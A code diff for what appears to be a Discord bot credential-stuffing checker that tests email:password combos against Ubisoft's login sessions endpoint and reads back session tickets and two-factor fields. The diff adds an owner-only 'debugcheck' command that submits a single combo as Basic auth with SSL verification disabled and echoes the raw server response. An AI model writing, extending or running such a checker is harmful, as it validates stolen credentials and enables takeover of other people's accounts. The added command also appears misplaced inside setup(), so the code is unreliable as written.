@@ -46,12 +46,7 @@ async def _check_one(session: aiohttp.ClientSession, email: str, password: str) 
             timeout=aiohttp.ClientTimeout(total=15),
         ) as r:
             status = r.status
-            text   = await r.text()
-            print(f"[CHECK] {email} → HTTP {status}: {text[:200]}")
-            try:
-                data = __import__('json').loads(text)
-            except Exception:
-                data = {}
+            data   = await r.json(content_type=None)
 
         twofa  = data.get("twoFactorAuthenticationTicket")
         ticket = data.get("ticket")
@@ -218,3 +213,34 @@ class Checker(commands.Cog):
 
 async def setup(bot):
     await bot.add_cog(Checker(bot))
+
+    @app_commands.command(name="debugcheck", description="[Owner] Test one account and show raw Ubisoft response.")
+    @app_commands.describe(combo="email:password to test")
+    async def debugcheck(self, interaction: discord.Interaction, combo: str):
+        if not await utils.owner_only(interaction): return
+        await interaction.response.defer(ephemeral=True)
+
+        if ":" not in combo:
+            return await interaction.followup.send("❌ Format: `email:password`", ephemeral=True)
+
+        email, password = combo.split(":", 1)
+        token = base64.b64encode(f"{email}:{password}".encode()).decode()
+
+        try:
+            async with aiohttp.ClientSession() as session:
+                async with session.post(
+                    UBI_SESSIONS,
+                    headers=_headers(f"Basic {token}"),
+                    json={},
+                    ssl=False,
+                    timeout=aiohttp.ClientTimeout(total=20),
+                ) as r:
+                    status = r.status
+                    body   = await r.text()
+
+            await interaction.followup.send(
+                f"**HTTP {status}**\n```json\n{body[:1800]}\n```",
+                ephemeral=True
+            )
+        except Exception as e:
+            await interaction.followup.send(f"❌ Exception: `{e}`", ephemeral=True)
